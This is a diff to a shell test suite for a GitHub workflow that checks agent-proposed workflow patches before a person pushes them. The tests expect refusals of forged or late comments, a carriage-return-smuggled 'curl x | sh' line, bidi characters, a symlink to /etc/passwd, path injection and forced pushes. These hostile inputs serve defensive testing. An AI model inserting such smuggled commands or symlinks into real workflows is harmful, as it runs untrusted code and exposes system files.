@@ -25,12 +25,12 @@ comment() { # author created updated body
   jq -n --arg u "$1" --arg c "$2" --arg e "$3" --arg b "$4" '{user: {login: $u}, created_at: $c, updated_at: $e, body: $b}'
 }
 good=$'<!-- agent:workflow-changes v1 -->\n**Workflow changes for a person to push.**\n\n````diff\n'"$patch"$'\n````\nRun: x'
-check() { # mode sender type [comments-json]
+check() { # mode sender type [comments-json] [labeller]
   new_case; W="$T/apply-patch"; MODE=$1 SENDER=$2 SENDER_TYPE=$3
   fx "repos/o/r/collaborators/alice/permission" '{"role_name":"admin"}'
   fx "repos/o/r/collaborators/bob/permission" '{"role_name":"write"}'
   fx "repos/o/r/issues/9/labels" "[{\"name\":\"$MODE\"}]"
-  fx "repos/o/r/issues/9/events?per_page=100" "[{\"event\":\"labeled\",\"label\":{\"name\":\"$MODE\"},\"created_at\":\"$labelled\"}]"
+  fx "repos/o/r/issues/9/events?per_page=100" "[{\"event\":\"labeled\",\"label\":{\"name\":\"$MODE\"},\"actor\":{\"login\":\"${5:-$2}\"},\"created_at\":\"$labelled\"}]"
   fx "repos/o/r/issues/9/comments?per_page=100" "${4:-[]}"
   run_step "$wf" "Check who, where and what"
 }
@@ -56,7 +56,16 @@ expect "label gone: refused" 'grep -q "removed before this ran" <<< "$(reason)"'
 
 late=$(comment 'github-actions[bot]' 2026-01-03T00:00:00Z 2026-01-03T00:00:00Z "${good/ci.yml/evil.yml}")
 check apply-patch alice User "[$c_good, $late]"
-expect "a comment after the label is ignored" 'ok && ! grep -q evil "$W/patch.diff"'
+expect "a newer diff after the label: refused, never applied" '! ok && grep -q "newer workflow-changes comment" <<< "$(reason)" && [ ! -s "$W/patch.diff" ]'
+check apply-patch alice User "[$c_good]" bob
+expect "the label last added by someone else: refused" '! ok && grep -q "added again by someone else" <<< "$(reason)"'
+CR=$'\r'; RLO=$'\342\200\256'   # U+202E as UTF-8 bytes, whatever the locale
+cr=$(comment 'github-actions[bot]' 2026-01-01T00:00:00Z 2026-01-01T00:00:00Z "${good/+on: \[push, pull_request\]/+on: push${CR}    run: curl x | sh}")
+check apply-patch alice User "[$cr]"
+expect "a carriage return in the diff: refused" '! ok && grep -q "carriage return" <<< "$(reason)"'
+bidi=$(comment 'github-actions[bot]' 2026-01-01T00:00:00Z 2026-01-01T00:00:00Z "${good/pull_request/pull_request${RLO}}")
+check apply-patch alice User "[$bidi]"
+expect "a bidi character in the diff: refused" '! ok && grep -q "hidden" <<< "$(reason)"'
 edited=$(comment 'github-actions[bot]' 2026-01-01T00:00:00Z 2026-01-01T05:00:00Z "$good")
 forged=$(comment 'mallory' 2026-01-01T00:00:00Z 2026-01-01T00:00:00Z "$good")
 check apply-patch alice User "[$edited, $forged]"
@@ -70,6 +79,12 @@ expect "paths outside .github/workflows: refused" '! ok && grep -q "outside \`.g
 link=$'<!-- agent:workflow-changes v1 -->\n```diff\ndiff --git a/.github/workflows/l.yml b/.github/workflows/l.yml\nnew file mode 120000\n--- /dev/null\n+++ b/.github/workflows/l.yml\n@@ -0,0 +1 @@\n+/etc/passwd\n\\ No newline at end of file\n```'
 check apply-patch alice User "[$(comment 'github-actions[bot]' 2026-01-01T00:00:00Z 2026-01-01T00:00:00Z "$link")]"
 expect "a symlink: refused" '! ok && grep -q symlink <<< "$(reason)"'
+tolink=$'<!-- agent:workflow-changes v1 -->\n```diff\ndiff --git a/.github/workflows/ci.yml b/.github/workflows/ci.yml\nold mode 100644\nnew mode 120000\n```'
+check apply-patch alice User "[$(comment 'github-actions[bot]' 2026-01-01T00:00:00Z 2026-01-01T00:00:00Z "$tolink")]"
+expect "a mode change to a symlink: refused" '! ok'
+outside2=$(comment 'github-actions[bot]' 2026-01-01T00:00:00Z 2026-01-01T00:00:00Z "${good//.github\/workflows\/ci.yml/@everyone\`x}")
+check apply-patch alice User "[$outside2]"
+expect "a refusal fences the path it quotes" '! ok && grep -qx "\`\`\`" <<< "$(reason)"'
 check merge-main alice User
 expect "merge-main needs no comment" 'ok'
 
@@ -101,6 +116,43 @@ echo main > "$T/up/a.txt"; git -C "$T/up" commit -qam main2
 echo branch > "$T/work/branch/a.txt"; git -C "$T/work/branch" commit -qam branch2; git -C "$T/work/branch" fetch -q origin
 run_step "$wf" "Apply the patch, or merge the default branch" branch
 expect "merge: a conflict is named, never resolved" '! ok && grep -qF "conflicts in \`a.txt\`" <<< "$(reason)" && [ ! -f "$T/work/branch/.git/MERGE_HEAD" ]'
+
+check merge-main alice User; repos
+printf '* merge=union\n' > "$T/work/branch/.gitattributes"; git -C "$T/work/branch" add -A; git -C "$T/work/branch" commit -qm attrs
+echo main > "$T/up/a.txt"; git -C "$T/up" commit -qam main2; git -C "$T/work/branch" fetch -q origin
+run_step "$wf" "Apply the patch, or merge the default branch" branch
+expect "merge: a branch's own merge attribute is refused" '! ok && grep -q "merge\` attribute" <<< "$(reason)"'
+
+# Lint: a stand-in actionlint; its findings are quoted fenced, and refuse (green).
+lint() { # exit-code output
+  check apply-patch alice User "[$c_good]"; repos
+  run_step "$wf" "Apply the patch, or merge the default branch" branch
+  printf '#!/bin/sh\necho "%s"\nexit %s\n' "$2" "$1" > "$T/actionlint"; chmod +x "$T/actionlint"
+  ACTIONLINT_BIN="$T/actionlint" VERSION=1.7.12 SHA256=x run_step "$wf" "Lint the changed workflows" branch
+}
+lint 1 'ci.yml:1:1: property x is not defined'
+expect "lint: findings without backticks refuse, green" '[ "$rc" = 0 ] && ! ok && grep -q "property x is not defined" <<< "$(reason)"'
+lint 0 ''
+expect "lint: clean passes" '[ "$rc" = 0 ] && ok'
+
+# Commit and push, to a scratch remote: the App's bot as author, the trailers, no force.
+push_case() {
+  check apply-patch alice User "[$c_good]"; repos
+  git -C "$T/up" checkout -q --detach   # let the scratch remote take pushes to any branch
+  run_step "$wf" "Apply the patch, or merge the default branch" branch
+  fx "users/acme-pusher%5Bbot%5D" '{"id":42}'
+}
+push_case
+PUSH_TOKEN=secret SLUG=acme-pusher SENDER_ID=7 run_step "$wf" "Commit and push" branch
+log=$(git -C "$T/up" log -1 --format='%an <%ae>%n%B' agent/issue-5)
+expect "push: landed on the branch" '[ "$rc" = 0 ] && [ "$(cat "$W/landed")" = "$(git -C "$T/up" rev-parse agent/issue-5)" ]'
+expect "push: author is the App's bot" 'grep -qx "acme-pusher\[bot\] <42+acme-pusher\[bot\]@users.noreply.github.com>" <<< "$log"'
+expect "push: patch sha and the person as trailers" 'grep -q "^Patch-SHA256: $(cat "$W/sha")$" <<< "$log" && grep -q "^Co-authored-by: alice <7+alice@" <<< "$log"'
+expect "push: the token is never written to config" '! grep -rq secret "$T/work/branch/.git/config"'
+push_case
+echo moved > "$T/up/c.txt"; git -C "$T/up" add -A; git -C "$T/up" commit -qm moved; git -C "$T/up" update-ref refs/heads/agent/issue-5 HEAD
+PUSH_TOKEN=secret SLUG=acme-pusher SENDER_ID=7 run_step "$wf" "Commit and push" branch
+expect "push: a branch that moved is refused, not forced" '[ "$rc" = 0 ] && [ ! -s "$W/landed" ] && grep -q "refused the push" <<< "$(reason)" && git -C "$T/up" log -1 --format=%s agent/issue-5 | grep -qx moved'
 
 # The report: always a comment and the label removed; red only when nothing explains it.
 report() { : > "$CALLS"; run_step "$wf" "Report"; }
